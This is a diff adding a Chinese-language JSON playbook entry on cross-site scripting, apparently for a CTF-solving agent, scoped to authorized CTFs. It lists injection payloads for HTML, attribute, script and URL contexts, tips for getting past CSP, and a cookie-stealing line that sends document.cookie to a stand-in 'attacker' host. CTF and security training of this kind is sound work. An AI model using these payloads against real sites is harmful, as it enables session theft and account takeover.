@@ -1,0 +1,27 @@
+{
+  "id": "web-xss-basic",
+  "title": "XSS：反射/存储/DOM 上下文识别与 cookie 窃取",
+  "category": "web-xss",
+  "tags": ["web", "xss", "反射", "存储", "dom", "cookie", "javascript", "onerror", "javascript:"],
+  "triggers": [
+    "xss",
+    "反射型",
+    "存储型",
+    "onerror",
+    "javascript:",
+    "document.cookie",
+    "<script>"
+  ],
+  "skill": "xss",
+  "budget": 5,
+  "playbook": [
+    "先找输出上下文：HTML 标签内 / 属性内 / script 内 / URL / DOM，不同上下文用不同闭合",
+    "HTML 标签内：`<script>alert(1)</script>`、`<img src=x onerror=alert(1)>`；属性内：`\"><script>...` 或 `\" onfocus=...`",
+    "script 内：闭合 `</script><script>...`；URL/javascript: 协议尝试 `javascript:alert(1)`",
+    "窃 cookie：`<script>new Image().src='http://attacker/?c='+document.cookie</script>`，平台/bot 会访问含 flag 的页面",
+    "有 CSP 时试 `onerror`/`<svg/onload>` 绕过或改策略；DOM XSS 查 location/URL 参数进 innerHTML/sink"
+  ],
+  "lesson": "XSS 关键是定位输出上下文再选择闭合方式；目标若是管理员/bot 页面，就用外带 cookie 或构造能触发 flag 的载荷。",
+  "applicability": "授权 CTF 中参数/存储进入 HTML 输出或 bot 访问的 XSS 场景。",
+  "status": "curated"
+}
